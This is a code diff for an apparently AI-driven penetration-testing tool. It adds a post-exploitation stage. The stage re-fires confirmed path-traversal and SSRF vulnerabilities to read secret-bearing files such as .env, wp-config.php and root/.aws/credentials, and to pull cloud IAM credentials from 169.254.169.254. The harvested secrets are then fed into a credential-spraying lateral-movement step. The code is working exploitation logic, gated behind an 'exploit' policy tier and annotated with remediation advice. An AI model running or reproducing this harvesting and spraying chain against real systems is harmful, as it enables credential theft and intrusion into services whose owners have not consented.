@@ -443,6 +443,10 @@ def _playbook_engagement(client, url, host, selected, allow_internal, max_steps,
             for sa in _scan_discovered(res, allow_internal, lang, cookies, authz):
                 _emit(attempts, sa, on_attempt)
 
+    # ---- post-exploitation: refire confirmed vectors for impact + chaining ----
+    for a in _postexploit_harvest(url, attempts, allow_internal, lang):
+        _emit(attempts, a, on_attempt)
+
     # ---- lateral movement: spray harvested credentials across discovered services ----
     for a in _credential_propagation(host, attempts, allow_internal, lang):
         _emit(attempts, a, on_attempt)
@@ -1050,6 +1054,167 @@ def _annotate_attack_path(res, wm, lang="en"):
                  if zh else
                  f"Attack path: {origin} → credential '{user}' → reused here (lateral movement).")
         f["description"] = (chain + " " + (f.get("description") or "")).strip()
+
+
+# Post-exploitation file targets pulled through a CONFIRMED path traversal — the
+# concrete impact beyond the single /etc/passwd proof. World-readable files plus
+# the config/.env/cloud-cred locations that most often carry DSNs and API keys.
+# Relative (no leading slash): substituted after the traversal's proven escape.
+_POSTEX_FILES = [
+    "etc/hosts", "proc/self/environ", "var/www/html/.env", "var/www/.env",
+    "app/.env", "var/www/html/config.php", "var/www/html/wp-config.php",
+    "etc/mysql/my.cnf", "root/.aws/credentials",
+]
+# Internal metadata endpoints pulled through a CONFIRMED SSRF. The demo exposes
+# an AWS-style metadata service on loopback; real engagements hit 169.254.169.254.
+_SSRF_META = [
+    "http://127.0.0.1:9010/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/latest/user-data",
+]
+
+
+def _confirmed_vector_url(a):
+    """Recover the proven request URL from a confirmed attempt — the last GET/POST
+    step that fired (for traversal the winning file read is the last step; for the
+    SSRF in-band check it is the only step)."""
+    for st in reversed(getattr(a, "steps", None) or []):
+        p = (getattr(st, "prompt", "") or "").strip()
+        if p.startswith("GET ") or p.startswith("POST "):
+            u = p.split(None, 1)[1].splitlines()[0].strip()
+            if u.startswith("http"):
+                return u
+    return None
+
+
+def _postex_rec(technique, title, req_url, body, secrets, owasp, mitre, note, remediation):
+    """Build an impact-forensics attempt. The response body goes into the step so
+    the downstream world model chain-harvests any secrets it carries."""
+    sev = "critical" if secrets else "high"
+    ev = note
+    if secrets:
+        ev += " — exposes " + "; ".join(secrets[:4])
+    desc = (f"A confirmed vector was re-fired to obtain {title.lower()}, proving impact beyond the "
+            f"initial proof" + (" — including content that exposes credentials/secrets." if secrets else "."))
+    return AttemptRec(
+        technique, f"Post-exploitation: {title}",
+        [StepRec("request", f"GET {req_url}", (body or "")[:1500],
+                 "active vector refire — pull high-value content for impact evidence")],
+        True, 1.0, evidence=ev,
+        findings=[{"title": "Post-exploitation impact: " + title, "severity": sev,
+                   "owasp": owasp, "mitre": mitre, "evidence": ev, "description": desc,
+                   "remediation": remediation}],
+        phase="exploit")
+
+
+def _refire_traversal(http, working_url, lang="en") -> list[AttemptRec]:
+    """Re-fire a confirmed path traversal to read additional high-value files."""
+    from . import world
+    out: list[AttemptRec] = []
+    i = working_url.rfind("etc/passwd")
+    if i < 0:
+        return out
+    prefix = working_url[:i]   # the proven escape sequence, up to the filename
+    base_body = None           # a 200 on a non-existent path = unreliable server
+    try:
+        br = http.get(prefix + "dagger-nope-should-not-exist")
+        if br.status_code == 200:
+            base_body = br.text or ""
+    except Exception:
+        base_body = None
+    pulled = 0
+    for rel in _POSTEX_FILES:
+        if pulled >= 6:
+            break
+        try:
+            r = http.get(prefix + rel)
+        except Exception:
+            continue
+        if r.status_code != 200:
+            continue
+        body = r.text or ""
+        if not body.strip() or (base_body is not None and body == base_body):
+            continue
+        pulled += 1
+        out.append(_postex_rec(
+            "postexploit-file-read", f"arbitrary file read (/{rel})",
+            prefix + rel, body, world.secrets_in(body), "A05", "T1190",
+            f"Read /{rel} via the confirmed traversal ({len(body)} bytes)",
+            "Patch the traversal (see the original finding); rotate any secret the exposed "
+            "files held; deny the web user filesystem access outside the document root."))
+    return out
+
+
+def _refire_ssrf(http, working_url, lang="en") -> list[AttemptRec]:
+    """Re-fire a confirmed SSRF to pull cloud-metadata / credential endpoints."""
+    from urllib.parse import urlsplit, parse_qs, urlencode, urlunsplit
+    from . import world
+    out: list[AttemptRec] = []
+    parts = urlsplit(working_url)
+    qs = parse_qs(parts.query)
+    key = next((k for k in qs if k.lower() in ("url", "uri", "target", "dest", "u", "path", "next")), None)
+    if key is None:
+        return out
+    pulled = 0
+    for meta in _SSRF_META:
+        if pulled >= 3:
+            break
+        newq = dict(qs)
+        newq[key] = [meta]
+        u = urlunsplit((parts.scheme, parts.netloc, parts.path, urlencode(newq, doseq=True), ""))
+        try:
+            r = http.get(u)
+        except Exception:
+            continue
+        if r.status_code != 200:
+            continue
+        body = r.text or ""
+        secrets = world.secrets_in(body)
+        if not secrets and not re.search(r"(AccessKeyId|SecretAccessKey|\bToken\b|aws_secret)", body, re.I):
+            continue
+        pulled += 1
+        out.append(_postex_rec(
+            "postexploit-ssrf-metadata", f"cloud metadata fetch ({meta})",
+            u, body, secrets, "A10", "T1552",
+            f"SSRF re-fired to fetch {meta} → returned credential material ({len(body)} bytes)",
+            "Patch the SSRF (allow-list outbound hosts, block link-local/metadata ranges); "
+            "rotate any exposed cloud credentials; require IMDSv2."))
+    return out
+
+
+def _postexploit_harvest(url, attempts, allow_internal, lang="en") -> list[AttemptRec]:
+    """Active vector refire + impact forensics. For a vuln ALREADY confirmed this
+    engagement, re-fire the proven vector to pull additional files/metadata — the
+    concrete impact — and surface each as an evidence artifact. The harvested
+    content lands in the returned attempts' steps, so the downstream world model
+    chain-harvests any credentials/secrets it exposes, feeding the spray step.
+
+    Gated at exploit tier: at lower tiers the single benign proof stands alone,
+    since this reads further (secret-bearing) files rather than one safe file."""
+    from . import policy
+    if not policy.allowed("exploit", policy.max_tier()):
+        return []
+    out: list[AttemptRec] = []
+    try:
+        http = access.client(url, allow_internal, timeout=config.REQUEST_TIMEOUT,
+                             follow_redirects=True, headers={"User-Agent": "Dagger-AI/operator"})
+    except Exception:
+        return out
+    handlers = {"encoded-traversal": _refire_traversal, "internal-metadata-fetch": _refire_ssrf}
+    done = set()
+    for a in attempts or []:
+        if not getattr(a, "success", False):
+            continue
+        tech = getattr(a, "technique", "") or ""
+        fn = handlers.get(tech)
+        if fn is None or tech in done:
+            continue
+        vec = _confirmed_vector_url(a)
+        if vec is None:
+            continue
+        done.add(tech)   # one refire per vector class per engagement
+        out += fn(http, vec, lang)
+    return out
 
 
 def _exploit_verification(url, attempts, lang="en", cookies="", authz="", allow_internal=False) -> list[AttemptRec]:
@@ -1781,6 +1946,11 @@ def _agentic_engagement(client, url, host, selected, allow_internal, max_steps,
                         on_attempt(plan_rec)
                     except Exception:
                         pass
+
+    # 2a1) POST-EXPLOITATION — refire a confirmed vector (traversal/SSRF) to pull
+    #      more files/metadata for impact evidence; harvested content feeds 2a2.
+    for a in _postexploit_harvest(url, attempts, allow_internal, lang):
+        _emit(attempts, a, on_attempt)
 
     # 2a2) LATERAL MOVEMENT — spray every harvested credential against the
     #      discovered auth services it has not been tried on (world-model chaining).
